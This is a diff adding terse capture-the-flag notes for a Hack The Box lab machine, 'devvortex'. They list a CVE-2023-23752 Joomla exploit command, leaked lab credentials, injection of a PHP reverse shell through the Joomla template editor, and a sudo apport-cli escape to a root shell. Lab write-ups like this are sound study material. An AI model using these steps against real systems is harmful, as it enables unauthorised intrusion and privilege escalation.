@@ -1,0 +1,16 @@
+devvortex.htb, dev.devvortex.htb#
+/robots.txt --> joomla 
+$ python3 CVE-2023-23752.py -u dev.devvortex.htb -o result.txt
+user:lewis password:P4ntherg0t1n5r3c0n## database:joomla
+
+http://dev.devvortex.htb/administrator/index.php?option=com_templates&view=template&id=222&file=L2luZGV4LnBocA%3D%3D&isMedia=0
+--> inject php rev shell
+
+mysql> use joomla;
+logan:tequieromucho
+
+logan$ sudo -l
+/usr/bin/apport-cli
+logan$ sudo /usr/bin/apport-cli -c /var/crash/xxx.crash less
+V
+!/bin/bash
